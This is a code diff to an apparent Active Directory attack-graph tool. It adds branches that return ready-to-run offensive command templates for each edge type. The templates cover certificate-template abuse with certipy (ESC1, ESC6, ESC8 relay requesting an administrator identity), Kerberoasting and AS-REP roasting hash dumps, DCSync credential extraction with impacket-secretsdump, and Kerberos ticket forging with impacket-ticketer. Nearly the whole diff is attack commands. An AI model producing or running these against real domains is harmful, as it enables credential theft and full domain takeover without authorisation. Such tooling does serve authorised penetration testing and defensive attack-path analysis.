@@ -366,4 +366,20 @@ class ADAttackGraph:
             return f"# Inherited group membership in '{tgt_name}'"
         elif etype == ADEdgeType.ADMIN_TO:
             return f"impacket-psexec 'DOMAIN/{src_name}@target_host' cmd.exe"
+        elif etype == ADEdgeType.ENROLL_ESC1:
+            return f"certipy req -u '{src_name}@domain' -p 'Pass' -ca 'CA-Name' -template '{tgt_name}' -upn 'administrator@domain'"
+        elif etype == ADEdgeType.NTLM_RELAY_ADCS_ESC8:
+            return "certipy relay -target 'http://ca.domain/certsrv/certfnsh.asp' -template 'DomainController'"
+        elif etype == ADEdgeType.CA_SAN_ABUSE_ESC6:
+            return f"certipy req -u '{src_name}@domain' -p 'Pass' -ca '{tgt_name}' -template 'User' -upn 'administrator@domain'"
+        elif etype == ADEdgeType.KERBEROAST:
+            return (
+                f"impacket-GetUserSPNs 'DOMAIN/{src_name}' -request -outputfile kerberoast.hashes"
+            )
+        elif etype == ADEdgeType.ASREP_ROAST:
+            return "impacket-GetNPUsers 'DOMAIN/' -usersfile users.txt -request -format hashcat -outputfile asrep.hashes"
+        elif etype == ADEdgeType.SYNC_ACCOUNT_DCSYNC:
+            return f"impacket-secretsdump 'DOMAIN/{src_name}:password@dc.corp.local'"
+        elif etype == ADEdgeType.SEAMLESS_SSO_ABUSE:
+            return "impacket-ticketer -nthash <AZUREADSSOACC_HASH> -domain-sid <SID> -domain domain.local administrator"
         return f"# Exploit {edge.label} relationship against {tgt_name}"
